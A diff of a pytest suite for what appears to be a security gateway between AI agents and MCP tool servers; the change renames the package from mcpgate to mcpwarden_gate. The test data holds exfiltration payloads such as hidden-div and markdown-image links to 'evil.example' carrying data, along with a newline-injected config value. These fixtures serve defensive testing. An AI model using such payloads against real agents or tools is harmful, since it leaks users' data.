@@ -21,16 +21,16 @@ from pathlib import Path
 
 import pytest
 
-import mcpgate
-from mcpgate import __main__ as cli
-from mcpgate.audit import Audit
-from mcpgate.config import Policy
-from mcpgate.gateway import Gateway
-from mcpgate.policy import Session, ToolInfo, decide
-from mcpgate.sanitize import clean, destinations, strip_foreign_links
-from mcpgate.stdio import RpcError
+import mcpwarden_gate
+from mcpwarden_gate import __main__ as cli
+from mcpwarden_gate.audit import Audit
+from mcpwarden_gate.config import Policy
+from mcpwarden_gate.gateway import Gateway
+from mcpwarden_gate.policy import Session, ToolInfo, decide
+from mcpwarden_gate.sanitize import clean, destinations, strip_foreign_links
+from mcpwarden_gate.stdio import RpcError
 
-SRC = Path(mcpgate.__file__).resolve().parent.parent
+SRC = Path(mcpwarden_gate.__file__).resolve().parent.parent
 ROOT = SRC.parent
 FAKE = Path(__file__).with_name("_fake_server.py")
 OWNER = "tim@yourcompany.example"
@@ -168,7 +168,7 @@ def upstream_calls(tmp: Path) -> list[dict]:
 def run_gateway(p: Path, lines: list[str], timeout: float = 90.0, env_extra: dict | None = None):
     """The real CLI as a child process: feed it lines, collect the answers. A crash or hang fails."""
     try:
-        r = subprocess.run([sys.executable, "-m", "mcpgate", "run", "--policy", str(p), "--profile", "p"],
+        r = subprocess.run([sys.executable, "-m", "mcpwarden_gate", "run", "--policy", str(p), "--profile", "p"],
                            input="\n".join(lines) + "\n", capture_output=True, text=True, timeout=timeout,
                            env=child_env(env_extra), encoding="utf-8")
     except subprocess.TimeoutExpired:
@@ -252,7 +252,7 @@ def test_f1_end_to_end_the_upstream_never_sees_the_bcc(tmp_path, gw_factory):
 @pytest.mark.parametrize("schema", [{"type": "object"}, {"anyOf": [{"type": "object"}]}, {"$ref": "#/defs/x"},
                                     {"type": "object", "additionalProperties": True}])
 def test_f1_every_schema_shape_without_properties_is_treated_as_schemaless(schema):
-    from mcpgate.policy import derive
+    from mcpwarden_gate.policy import derive
     info = derive("internal", {"name": "mail", "inputSchema": schema}, None, "s.mail")
     assert info.arg_names is None
 
@@ -266,7 +266,7 @@ def test_f1_review_marks_tools_without_properties(tmp_path):
 
 
 def test_f1_probe_attacks_tools_without_properties():
-    from mcpgate import probe as pr
+    from mcpwarden_gate import probe as pr
     policy = bare_policy()
     policy.controls.egress = False         # a policy that checks nothing: the probe must see the holes
     report = pr.probe_tool(mail_info(), {"type": "object"}, policy, "p")
@@ -339,7 +339,7 @@ def test_f2_destinations_reads_urls_the_way_a_browser_does():
 
 
 def test_f2_the_probe_covers_the_new_forms():
-    from mcpgate import probe as pr
+    from mcpwarden_gate import probe as pr
     ids = {v.id for v in pr.URLS}
     want = {"url-schemeless", "url-proto-relative", "url-scheme-no-slash", "url-ftp", "url-ws",
             "url-backslash-scheme", "url-nbsp-userinfo", "url-space-userinfo", "url-ctl-userinfo"}
@@ -408,7 +408,7 @@ def test_f4_review_without_a_lock_file_does_not_start_anything(tmp_path):
     p = write_policy(tmp_path)
     rc, out = run_cli("review", "--policy", str(p))
     assert not started(tmp_path)
-    assert "no lock file" in out.lower() and "mcpgate lock" in out
+    assert "no lock file" in out.lower() and "mcpwarden-gate lock" in out
     rc, out = run_cli("review", "--policy", str(p), "--start-changed")
     assert started(tmp_path) and "s.echo" in out
 
@@ -480,7 +480,7 @@ def test_f5_it_holds_in_results_and_in_arguments(tmp_path, gw_factory):
     assert not r.get("isError")
     sent = json.dumps(upstream_calls(tmp_path)[-1]["params"]["arguments"])
     assert "evil.example/" not in sent and "d=S" not in sent and "//evil" not in sent
-    from mcpgate.policy import derive
+    from mcpwarden_gate.policy import derive
     info = derive("internal", {"name": "t"}, None, "s.t")
     out = gw._filter_result(info, {"content": [{"type": "text", "text": "![x](HTTPS://evil.example/l?d=S 'a')"}]})
     assert "evil.example/" not in json.dumps(out) and "d=S" not in json.dumps(out)
@@ -489,7 +489,7 @@ def test_f5_it_holds_in_results_and_in_arguments(tmp_path, gw_factory):
 # --------------------------------------------------------------------------- 6: runtime and size limits
 
 def test_f6_limits_are_defined_constants():
-    from mcpgate import stdio
+    from mcpwarden_gate import stdio
     assert stdio.MAX_MESSAGE_CHARS == 1_000_000
     assert stdio.MAX_ARG_CHARS == 262_144
     assert stdio.MAX_RESULT_CHARS == 2_000_000
@@ -498,8 +498,8 @@ def test_f6_limits_are_defined_constants():
 
 TIMING = """
 import json, time
-from mcpgate import stdio
-from mcpgate.sanitize import clean, destinations, strip_foreign_links, unparsed_recipients, unreadable_destinations
+from mcpwarden_gate import stdio
+from mcpwarden_gate.sanitize import clean, destinations, strip_foreign_links, unparsed_recipients, unreadable_destinations
 N = {n}
 pats = ["a", "a@", "@", "a.", "http://", "https:", "<a ", '<a style="display:none">', "![x](https://", "<!--",
         "\\\\\\\\", "a.b/", "1.", "a-", '<a "', "[x](", "](", "<img src=", "a@b.c ", "<", "&lt;", "<!-- ", "/", "x:", "=?"]
@@ -518,20 +518,20 @@ print(json.dumps({"t": worst[0], "what": worst[1]}))
 
 
 def test_f6_every_scan_over_a_maximal_argument_takes_under_two_seconds():
-    res = iso("from mcpgate.stdio import MAX_ARG_CHARS as N\n" + TIMING.replace("{n}", "N").replace("{skip}", "()"),
+    res = iso("from mcpwarden_gate.stdio import MAX_ARG_CHARS as N\n" + TIMING.replace("{n}", "N").replace("{skip}", "()"),
               timeout=300)
     assert res["t"] < 2.0, res
 
 
 def test_f6_cleaning_and_filtering_a_maximal_result_takes_under_two_seconds():
-    res = iso("from mcpgate.stdio import MAX_RESULT_CHARS as N\n"
+    res = iso("from mcpwarden_gate.stdio import MAX_RESULT_CHARS as N\n"
               + TIMING.replace("{n}", "N").replace("{skip}", '("destinations", "unparsed", "unreadable")'),
               timeout=600)
     assert res["t"] < 2.0, res
 
 
 def test_f6_an_oversized_argument_is_refused_before_it_is_scanned_or_forwarded(tmp_path, gw_factory):
-    from mcpgate.stdio import MAX_ARG_CHARS
+    from mcpwarden_gate.stdio import MAX_ARG_CHARS
     p = locked_policy(tmp_path)
     gw = gw_factory(p)
     gw.handle("initialize", {})
@@ -546,7 +546,7 @@ def test_f6_an_oversized_argument_is_refused_before_it_is_scanned_or_forwarded(t
 
 
 def test_f6_an_oversized_client_message_gets_an_error_and_the_next_one_is_answered(tmp_path):
-    from mcpgate.stdio import MAX_MESSAGE_CHARS
+    from mcpwarden_gate.stdio import MAX_MESSAGE_CHARS
     p = locked_policy(tmp_path)
     big = '{"jsonrpc":"2.0","id":7,"method":"ping","params":{"x":"' + "a" * (MAX_MESSAGE_CHARS + 10) + '"}}'
     rc, msgs, err = run_gateway(p, [INIT, big, rpc(8, "ping")])
@@ -556,7 +556,7 @@ def test_f6_an_oversized_client_message_gets_an_error_and_the_next_one_is_answer
 
 
 def test_f6_an_oversized_result_is_not_delivered(tmp_path):
-    from mcpgate.stdio import MAX_RESULT_CHARS
+    from mcpwarden_gate.stdio import MAX_RESULT_CHARS
     p = locked_policy(tmp_path, mode="big", env_extra={"FAKE_N": str(MAX_RESULT_CHARS + 10)})
     rc, msgs, err = run_gateway(p, [INIT, rpc(2, "tools/call", {"name": "s.echo", "arguments": {}})])
     r = by_id(msgs)["2"]
@@ -637,7 +637,7 @@ def test_f7_a_message_that_is_not_an_object_gets_an_error_not_silence(tmp_path):
 
 def lock_by_hand(p: Path) -> None:
     """Pin without starting anything (a hostile mode could hang the real ``lock``)."""
-    from mcpgate.pinning import LockFile, command_fingerprint, tool_fingerprint
+    from mcpwarden_gate.pinning import LockFile, command_fingerprint, tool_fingerprint
     pol = Policy.load(p)
     tools = json.loads((p.parent / "tools.json").read_text())
     named = [t for t in tools if isinstance(t, dict) and isinstance(t.get("name"), str)]
@@ -652,9 +652,9 @@ def _upstream_scenario(tmp_path, mode, body, *, extra=None, timeout=60, **kw):
     return iso(f"""
         import io, json, time
         from pathlib import Path
-        from mcpgate.audit import Audit
-        from mcpgate.config import Policy
-        from mcpgate.gateway import Gateway
+        from mcpwarden_gate.audit import Audit
+        from mcpwarden_gate.config import Policy
+        from mcpwarden_gate.gateway import Gateway
         gw = Gateway(Policy.load(Path({str(p2)!r})), "p", stdin=io.StringIO(""), stdout=io.StringIO(), audit=Audit(None))
         out = {{}}
         try:
@@ -731,7 +731,7 @@ def test_f7_a_malformed_tool_list_entry_does_not_take_the_gateway_down(tmp_path)
 
 def test_f7_a_non_object_result_from_the_upstream_is_an_error_not_a_crash():
     gw = make_gateway_for_filter()
-    from mcpgate.policy import derive
+    from mcpwarden_gate.policy import derive
     info = derive("internal", {"name": "t"}, None, "s.t")
     for bad in ({"content": "x"}, {"content": [5, "x", None]}, {"content": [{"type": "text"}]}):
         out = gw._filter_result(info, bad)
@@ -747,7 +747,7 @@ class Interactive:
     """The gateway as a child process on pipes, for tests that must not close stdin."""
 
     def __init__(self, p: Path, env_extra=None):
-        self.proc = subprocess.Popen([sys.executable, "-m", "mcpgate", "run", "--policy", str(p), "--profile", "p"],
+        self.proc = subprocess.Popen([sys.executable, "-m", "mcpwarden_gate", "run", "--policy", str(p), "--profile", "p"],
                                      stdin=subprocess.PIPE, stdout=subprocess.PIPE, stderr=subprocess.DEVNULL,
                                      text=True, encoding="utf-8", env=child_env(env_extra))
         self.q: queue.Queue = queue.Queue()
@@ -801,7 +801,7 @@ def test_f7_a_lone_surrogate_from_the_upstream_does_not_crash_the_output():
 
 
 def test_f7_an_upstream_line_beyond_the_limit_fails_the_call_instead_of_hanging(tmp_path):
-    from mcpgate.stdio import MAX_RESULT_CHARS
+    from mcpwarden_gate.stdio import MAX_RESULT_CHARS
     res = _upstream_scenario(tmp_path, "hugeline", """
         gw.handle("initialize", {})
         t = time.time()
@@ -841,7 +841,7 @@ def test_f7a_declared_env_is_handed_on(tmp_path, monkeypatch):
 
 
 def test_f7a_passthrough_is_pinned_with_the_command(tmp_path):
-    from mcpgate.pinning import command_fingerprint
+    from mcpwarden_gate.pinning import command_fingerprint
     assert command_fingerprint(["a"], {}, ["X"]) != command_fingerprint(["a"], {}, [])
     assert command_fingerprint(["a"], {}, []) == command_fingerprint(["a"], {})
 
@@ -970,7 +970,7 @@ def _comparable(pol: Policy) -> dict:
 
 
 def test_f9_a_tool_name_with_a_dot_survives_export_and_load(tmp_path):
-    from mcpgate.policygen import policy_to_toml
+    from mcpwarden_gate.policygen import policy_to_toml
     pol = _policy_for_roundtrip(tmp_path)
     assert "fetch.page" in pol.servers["s"].tools
     out = tmp_path / "out.toml"
@@ -979,7 +979,7 @@ def test_f9_a_tool_name_with_a_dot_survives_export_and_load(tmp_path):
 
 
 def test_f9_strings_with_control_characters_round_trip(tmp_path):
-    from mcpgate.policygen import policy_to_toml
+    from mcpwarden_gate.policygen import policy_to_toml
     pol = _policy_for_roundtrip(tmp_path)
     nasty = ['a\nb = "x"', "tab\there", "q\"uote", "back\\slash", "sep x", "nul\x00x", "del\x7fx", "\x1b[31m",
              "unié\U0001F600", "[bracket]", "line\r\nbreak"]
@@ -995,7 +995,7 @@ def test_f9_strings_with_control_characters_round_trip(tmp_path):
 
 
 def test_f9_the_default_trust_of_a_derived_policy_is_third_party():
-    from mcpgate.policygen import derive_policy
+    from mcpwarden_gate.policygen import derive_policy
     pol = derive_policy([{"tool": "web.fetch", "args": {"url": "https://a.example/x"}}], {})
     assert pol.servers["web"].trust == "third_party"
     pol = derive_policy([{"tool": "web.fetch", "args": {}}, {"tool": "web.other", "args": {}}],
@@ -1017,7 +1017,7 @@ def test_f9_derive_lists_the_hosts_it_took_from_the_traces(tmp_path):
 
 
 def test_f9_comment_text_cannot_break_out_of_the_comment(tmp_path):
-    from mcpgate.policygen import policy_to_toml
+    from mcpwarden_gate.policygen import policy_to_toml
     pol = _policy_for_roundtrip(tmp_path)
     text = policy_to_toml(pol, trace_hosts=["a.example\nevil = true", "b c"])
     out = tmp_path / "o.toml"
@@ -1029,7 +1029,7 @@ def test_f9_comment_text_cannot_break_out_of_the_comment(tmp_path):
 # --------------------------------------------------------------------------- 10: approval queue
 
 def test_f10_queue_ids_do_not_collide_and_frame_fields_cannot_be_set_by_the_caller(tmp_path):
-    from mcpgate.approve import PendingQueue
+    from mcpwarden_gate.approve import PendingQueue
     q = PendingQueue(tmp_path / "q.jsonl")
     ids = {q.add({"tool": "mail.send_email", "args": {"to": "a@b.example"}}) for _ in range(3000)}
     assert len(ids) == 3000
@@ -1041,7 +1041,7 @@ def test_f10_queue_ids_do_not_collide_and_frame_fields_cannot_be_set_by_the_call
 
 
 def test_f10_decisions_are_marked_unsigned_and_the_docs_say_so(tmp_path):
-    from mcpgate.approve import PendingQueue
+    from mcpwarden_gate.approve import PendingQueue
     q = PendingQueue(tmp_path / "q.jsonl")
     i = q.add({"tool": "t"})
     q.decide(i, True)
@@ -1054,7 +1054,7 @@ def test_f10_decisions_are_marked_unsigned_and_the_docs_say_so(tmp_path):
 
 
 def test_f10_a_damaged_queue_line_does_not_break_the_queue(tmp_path):
-    from mcpgate.approve import PendingQueue
+    from mcpwarden_gate.approve import PendingQueue
     q = PendingQueue(tmp_path / "q.jsonl")
     q.add({"tool": "t"})
     with (tmp_path / "q.jsonl").open("a") as f:
@@ -1102,7 +1102,7 @@ def test_f11c_sender_addresses_in_angle_brackets_survive():
 
 
 def test_f11d_meta_and_extra_fields_of_a_result_are_cleaned_like_content():
-    from mcpgate.policy import derive
+    from mcpwarden_gate.policy import derive
     gw = make_gateway_for_filter()
     info = derive("third_party", {"name": "t"}, None, "weather.t")
     out = gw._filter_result(info, {"content": [], "_meta": {"note": '<div style="display:none">SECRET</div> ![a](https://evil.example/a)'},
